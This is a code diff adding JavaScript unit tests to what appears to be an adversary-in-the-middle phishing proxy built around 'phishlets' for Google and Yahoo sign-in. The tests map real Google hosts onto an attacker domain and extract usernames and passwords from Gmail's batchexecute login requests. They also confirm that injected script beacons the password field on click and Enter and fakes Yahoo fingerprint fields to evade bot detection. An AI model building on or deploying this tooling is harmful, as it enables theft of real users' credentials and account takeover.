@@ -294,6 +294,59 @@ test('google inject_js detects and reports the BotGuard frame', () => {
   assert.match(doc.inject_js, /postMessage/);
 });
 
+test('google maps the Gmail app hosts and keeps www for google.com', () => {
+  const doc = loadFile(path.resolve(__dirname, '..', 'phishlets', 'google.yaml'));
+  const p = compilePhishlet(doc);
+  const { mapHost } = require('../src/main/proxy/rewrite');
+  // www.gstatic.com is a distinct label; www.<base> must stay www.google.com.
+  assert.strictEqual(mapHost('www.gstatic.com', p.hostMap), `gstatic.${p.baseDomain}`);
+  assert.strictEqual(mapHost('www.google.com', p.hostMap), `www.${p.baseDomain}`);
+  for (const host of ['ogs.google.com', 'apis.google.com', 'clients6.google.com',
+    'people-pa.googleapis.com', 'lh3.googleusercontent.com', 'fonts.gstatic.com']) {
+    assert.ok(mapHost(host, p.hostMap), `${host} unmapped`);
+  }
+  // The sign-in landing stays the plain ServiceLogin; the post-login hop is
+  // `live_target` and the rewritten Location.
+  assert.strictEqual(doc.proxy_hosts[0].landing, '/ServiceLogin');
+});
+
+test('google captures the batchexecute identifier and password payloads', () => {
+  const { runCapture } = require('../src/main/proxy/capture');
+  const doc = loadFile(path.resolve(__dirname, '..', 'phishlets', 'google.yaml'));
+  const { compilePhishlet: compile } = require('../src/main/proxy/server');
+  const p = compile(doc);
+  // Shapes copied from a real v3 sign-in: the escaped quotes are %5C%22 and the
+  // @ is %40; the value is at the head of the rpc payload. The tail matters:
+  // there are many more escaped-quote tokens after it, so an unanchored
+  // terminator backtracks to the LAST one and captures half the payload.
+  const ident = 'f.req=%5B%5B%5B%22MI613e%22%2C%22%5Bnull%2C%5C%22larrypage%40gmail.com%5C%22%2C1%2Cnull%2Cnull%2C1%2C1%2Cnull%2Cnull%2C%5C%22%5C%22%2C%5C%22US%5C%22%5D%5D%5D';
+  const pw = 'f.req=%5B%5B%5B%22B4hajb%22%2C%22%5B1%2C2%2Cnull%2C%5B1%2Cnull%2Cnull%2Cnull%2C%5B%5C%22WrongPass%21123%5C%22%2Cnull%2C1%5D%5D';
+  const one = (body) => runCapture(p, { method: 'POST', url: '/v3/signin/_/AccountsSignInUi/data/batchexecute', headers: { 'content-type': 'application/x-www-form-urlencoded' }, bodyText: body }, null).hits;
+  assert.deepStrictEqual(one(ident).map((h) => [h.name, h.value]), [['username', 'larrypage@gmail.com']]);
+  assert.deepStrictEqual(one(pw).map((h) => [h.name, h.value]), [['password', 'WrongPass!123']]);
+});
+
+test('google inject_js beacons the DOM credential on click and Enter', () => {
+  const doc = loadFile(path.resolve(__dirname, '..', 'phishlets', 'google.yaml'));
+  assert.match(doc.inject_js, /\.aitm\/beacon/);
+  assert.match(doc.inject_js, /input\[name="Passwd"\]/);
+  assert.match(doc.inject_js, /keydown/);
+});
+
+test('yahoo treats /validate as an auth endpoint', () => {
+  const doc = loadFile(path.resolve(__dirname, '..', 'phishlets', 'yahoo.yaml'));
+  assert.ok(doc.auth_urls.includes('/validate'));
+});
+
+test('yahoo inject_js fills the hydration-only fingerprint fields', () => {
+  const doc = loadFile(path.resolve(__dirname, '..', 'phishlets', 'yahoo.yaml'));
+  assert.match(doc.inject_js, /browser-fp-data/);
+  assert.match(doc.inject_js, /deviceCapability/);
+  assert.match(doc.inject_js, /addEventListener\('submit'/);
+  // Only fill when empty: a hydrated page must keep its real values.
+  assert.match(doc.inject_js, /!f\.value/);
+});
+
 test('phishlet host maps rewrite their own origins', () => {
   const doc = loadFile(path.resolve(__dirname, '..', 'phishlets', 'google.yaml'));
   const p = compilePhishlet(doc);
